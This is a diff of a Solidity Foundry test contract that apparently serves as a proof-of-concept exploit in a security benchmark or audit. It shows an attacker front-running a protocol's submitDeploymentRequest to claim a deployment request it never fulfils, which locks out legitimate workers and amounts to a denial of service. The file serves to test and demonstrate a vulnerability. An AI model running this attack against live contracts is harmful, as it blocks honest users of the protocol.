@@ -1,66 +1,43 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_108_L09_r1 is ExhibitHarness {
-    address internal constant VICTIM = address(0xBEEF);
-    address internal constant LEGIT_WORKER = address(0x1234);
-    address internal constant ATTACKER = address(0xBAD);
+    address constant LEGIT_WORKER = address(0xB0B);
+    address constant ATTACKER = address(0xBAD);
+    address constant USER = address(0xCAFE);
 
-    function _createRequest(bytes32 pid) internal returns (bytes32 reqID) {
-        vm.prank(VICTIM);
-        reqID = blueprint.createAgentWithToken(
-            pid, "base64Proposal", address(0), "serverURL", address(mockToken)
-        );
+    bytes4 constant SUBMIT_DEPLOYMENT = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+
+    function _createRequest(bytes32 pid) private returns (bytes32 reqId) {
+        vm.prank(USER);
+        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
-
-        // Setup payment token and cost
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-
-        // Victim funds and approves protocol
-        mockToken.mint(VICTIM, 1000e18);
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        // Two fresh unclaimed deployment requests
-        bytes32 pid1 = bytes32(uint256(1));
-        bytes32 pid2 = bytes32(uint256(2));
-        bytes32 req1 = _createRequest(pid1);
-        bytes32 req2 = _createRequest(pid2);
-
         _attacker(ATTACKER);
+        _protocol(address(blueprint));
 
-        // BEFORE: legitimate worker claims request 1 successfully
+        bytes32 pidA = bytes32(uint256(0xA1));
+        bytes32 pidB = bytes32(uint256(0xB2));
+        bytes32 reqA = _createRequest(pidA);
+        bytes32 reqB = _createRequest(pidB);
+
+        // Probe 1: legitimate worker claims a fresh request successfully.
+        bytes memory dataA = abi.encodeWithSelector(SUBMIT_DEPLOYMENT, pidA, reqA);
         vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe(
-            "claimDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
-        );
-        assertTrue(okBefore, "legitimate claim before attack failed");
+        bool okBefore = _probe("legitWorkerClaim", address(blueprint), dataA);
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        // ATTACK: malicious worker claims request 2 and never fulfills it
+        // Attacker binds request B to itself, never fulfilling it.
         vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, req2);
+        blueprint.submitDeploymentRequest(pidB, reqB);
 
-        // AFTER: legitimate worker cannot claim the fresh request 2
+        // Probe 2: legitimate worker can no longer claim fresh request B.
+        bytes memory dataB = abi.encodeWithSelector(SUBMIT_DEPLOYMENT, pidB, reqB);
         vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe(
-            "claimDeploymentRequest",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
-        );
-        assertFalse(okAfter, "legitimate claim after attack should revert (DoS)");
-
-        // Third party cannot submit proof for attacker-claimed request
-        vm.prank(VICTIM);
-        vm.expectRevert("Wrong worker address");
-        blueprint.submitProofOfDeployment(pid2, req2, "proof");
+        bool okAfter = _probe("legitWorkerClaim", address(blueprint), dataB);
+        assertFalse(okAfter, "legit worker should be blocked after attacker claim");
     }
 }
